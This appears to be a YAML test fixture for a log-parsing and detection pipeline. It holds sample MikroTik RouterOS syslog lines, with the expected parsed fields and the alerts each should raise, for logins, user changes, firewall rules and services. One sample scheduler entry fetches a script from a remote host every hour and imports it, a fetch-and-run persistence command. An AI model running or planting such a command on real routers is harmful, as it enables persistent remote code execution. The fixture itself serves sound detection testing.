@@ -1,0 +1,156 @@
+# Sample lines as RouterOS sends them with remote-log-format=syslog and
+# add-topics-string=yes, relayed through rsyslog to the agent.
+# Addresses are documentation ranges (RFC 5737), the MAC is locally administered.
+cases:
+  - name: login failure
+    event: "Dec 19 12:04:17 gw01 system,error,critical login failure for user nosuchuser from 192.0.2.98 via ssh"
+    expect:
+      event.action: authentication-failure
+      event.outcome: failure
+      user.name: nosuchuser
+      source.ip: 192.0.2.98
+      network.protocol: ssh
+      observer.hostname: gw01
+    rules: []
+  - name: login from private address raises nothing
+    event: "Dec 19 12:05:01 gw01 system,info,account user admin logged in from 192.168.88.10 via ssh"
+    expect:
+      event.action: logged-in
+      event.outcome: success
+      user.name: admin
+    rules: []
+  - name: login from public address
+    event: "Dec 19 12:05:01 gw01 system,info,account user admin logged in from 203.0.113.50 via winbox"
+    expect:
+      event.action: logged-in
+      source.ip: 203.0.113.50
+      network.protocol: winbox
+    rules:
+      - "RouterOS login from a public IP address - {{user.name}} from {{source.ip}}"
+  - name: telnet login from private address
+    event: "Dec 19 12:05:02 gw01 system,info,account user admin logged in from 192.168.88.10 via telnet"
+    expect:
+      network.protocol: telnet
+    rules:
+      - "RouterOS login over a clear-text service - {{user.name}} via {{network.protocol}}"
+  - name: logout
+    event: "Dec 19 12:09:44 gw01 system,info,account user admin logged out from 192.0.2.98 via ssh"
+    expect:
+      event.action: logged-out
+    rules: []
+  - name: logging rule added is not tampering
+    event: "Dec 19 12:04:12 gw01 system,info log rule added by ssh-cmd:admin@192.0.2.98 (*14 = /system logging add action=remote1 topics=info)"
+    expect:
+      event.action: config-created
+      user.name: admin
+      source.ip: 192.0.2.98
+      network.protocol: ssh-cmd
+      process.command_line: "/system logging add action=remote1 topics=info"
+    rules: []
+  - name: logging rule disabled
+    event: "Dec 19 12:06:30 gw01 system,info log rule changed by ssh-cmd:admin@192.0.2.98/action:1552 (/system logging set *14 disabled=yes)"
+    expect:
+      event.action: config-modified
+      process.command_line: "/system logging set *14 disabled=yes"
+    rules:
+      - "RouterOS logging rule or action changed or removed - {{user.name}}"
+  - name: user added to read group
+    event: "Dec 19 12:06:31 gw01 system,info user ops added by ssh-cmd:admin@192.0.2.98 (*4 = /user add disabled=yes group=read name=ops)"
+    expect:
+      event.action: user-created
+      user.target.name: ops
+    rules: []
+  - name: user moved to full group
+    event: "Dec 19 12:06:32 gw01 system,info user ops changed by ssh-cmd:admin@192.0.2.98/action:1541 (/user set ops group=full)"
+    expect:
+      event.action: user-modified
+      user.target.name: ops
+    rules:
+      - "RouterOS user created or moved to the full group - {{user.target.name}}"
+  - name: password change logs empty command
+    event: "Dec 19 12:06:33 gw01 system,info user ops changed by ssh-cmd:admin@192.0.2.98/action:1542 ()"
+    expect:
+      event.action: user-modified
+      user.target.name: ops
+    rules: []
+  - name: user removed
+    event: "Dec 19 12:06:34 gw01 system,info user ops removed by ssh-cmd:admin@192.0.2.98/action:1543 (/user remove *4)"
+    expect:
+      event.action: user-deleted
+    rules: []
+  - name: scheduler entry downloads and imports a script
+    event: 'Dec 19 12:06:35 gw01 system,info new script scheduled by ssh-cmd:admin@192.0.2.98 (*2 = /system scheduler add interval=1h name=upd on-event="/tool fetch url=http://203.0.113.9/a.rsc; /import a.rsc")'
+    expect:
+      event.action: scheduled-task-created
+    rules:
+      - "RouterOS script or scheduler entry downloads or imports code - {{user.name}}"
+  - name: scheduler entry without fetch
+    event: 'Dec 19 12:06:35 gw01 system,info new script scheduled by ssh-cmd:admin@192.0.2.98 (*3 = /system scheduler add interval=1d name=backup on-event="/system backup save name=nightly")'
+    expect:
+      event.action: scheduled-task-created
+    rules: []
+  - name: scheduler entry removed
+    event: "Dec 19 12:06:36 gw01 system,info script removed from scheduler by ssh-cmd:admin@192.0.2.98/action:1544 (/system scheduler remove *2)"
+    expect:
+      event.action: scheduled-task-deleted
+    rules: []
+  - name: telnet service enabled
+    event: "Dec 19 12:06:37 gw01 system,info ip service changed by ssh-cmd:admin@192.0.2.98/action:1546 (/ip service set telnet disabled=no)"
+    expect:
+      event.action: config-modified
+    rules:
+      - "RouterOS clear-text management service enabled - {{user.name}}"
+  - name: telnet service disabled
+    event: "Dec 19 12:06:37 gw01 system,info ip service changed by ssh-cmd:admin@192.0.2.98/action:1547 (/ip service set telnet disabled=yes)"
+    expect:
+      event.action: config-modified
+    rules: []
+  - name: accept rule on input chain
+    event: "Dec 19 12:06:38 gw01 system,info filter rule added by ssh-cmd:admin@192.0.2.98 (*105 = /ip firewall filter add action=accept chain=input dst-port=8291 protocol=tcp)"
+    expect:
+      event.action: firewall-rule-added
+    rules:
+      - "RouterOS accept rule added to the input chain - {{user.name}}"
+  - name: drop rule on input chain
+    event: "Dec 19 12:06:38 gw01 system,info filter rule added by ssh-cmd:admin@192.0.2.98 (*106 = /ip firewall filter add action=drop chain=input in-interface=ether1)"
+    expect:
+      event.action: firewall-rule-added
+    rules: []
+  - name: port forward added
+    event: "Dec 19 12:06:39 gw01 system,info nat rule added by ssh-cmd:admin@192.0.2.98 (*8 = /ip firewall nat add action=dst-nat chain=dstnat dst-port=3389 protocol=tcp to-addresses=192.0.2.10)"
+    expect:
+      event.action: firewall-rule-added
+    rules:
+      - "RouterOS port forward (dst-nat) rule added or changed - {{user.name}}"
+  - name: filter rule removed
+    event: "Dec 19 12:06:40 gw01 system,info filter rule removed by ssh-cmd:admin@192.0.2.98/action:1549 (/ip firewall filter remove *105)"
+    expect:
+      event.action: firewall-rule-deleted
+    rules: []
+  - name: address list entry is a plain config change
+    event: "Dec 19 12:06:41 gw01 system,info address list entry added by ssh-cmd:admin@192.0.2.98 (*4BE3 = /ip firewall address-list add address=198.51.100.77 list=blocked)"
+    expect:
+      event.action: config-created
+    rules: []
+  - name: firewall log with prefix and state
+    event: "Dec 19 12:07:00 gw01 firewall,info WAN-DROP input: in:ether1 out:(unknown 0), connection-state:new src-mac 02:00:00:00:00:01, proto TCP (SYN), 198.51.100.20:47556->203.0.113.1:80, len 40"
+    expect:
+      rule.name: WAN-DROP
+      rule.ruleset: input
+      observer.ingress.interface.name: ether1
+      network.transport: tcp
+      source.ip: 198.51.100.20
+      destination.port: 80
+    rules: []
+  - name: firewall log without prefix
+    event: "Dec 19 12:07:01 gw01 firewall,info input: in:ether1 out:(unknown 0), src-mac 02:00:00:00:00:01, proto UDP, 198.51.100.21:443->203.0.113.1:51300, len 94"
+    expect:
+      rule.ruleset: input
+      network.transport: udp
+      destination.port: 51300
+    rules: []
+  - name: www-ssl is not clear text
+    event: "Dec 19 12:06:37 gw01 system,info ip service changed by ssh-cmd:admin@192.0.2.98/action:1548 (/ip service set www-ssl disabled=no)"
+    expect:
+      event.action: config-modified
+    rules: []
